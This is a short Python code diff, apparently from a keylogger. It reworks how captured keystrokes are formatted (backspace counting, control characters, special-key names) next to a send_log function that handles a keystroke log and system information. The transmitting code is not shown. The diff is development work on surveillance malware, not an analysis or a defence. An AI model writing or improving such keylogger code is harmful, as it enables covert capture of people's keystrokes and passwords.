@@ -33,22 +33,22 @@ def format_key(key):
         if key.char == '\b':
             backspace_count += 1
             return ""
-        elif ord(key.char) < 32:
+        if ord(key.char) < 32 and key.char not in ("\n", "\t"):
             return ""
-        else:
-            backspace_count = 0
-            return key.char
+        return key.char
     except AttributeError:
         if key == keyboard.Key.space:
             return " "
         elif key == keyboard.Key.enter:
             return "\n"
         elif key == keyboard.Key.backspace:
+            backspace_count += 1
             return ""
         elif key == keyboard.Key.tab:
             return "\t"
         else:
-            return f"[{key.name}] "
+            key_name = getattr(key, "name", None) or str(key)
+            return f" `[{key_name}]` "
 
 def send_log():
     global key_log, backspace_count, system_info_sent
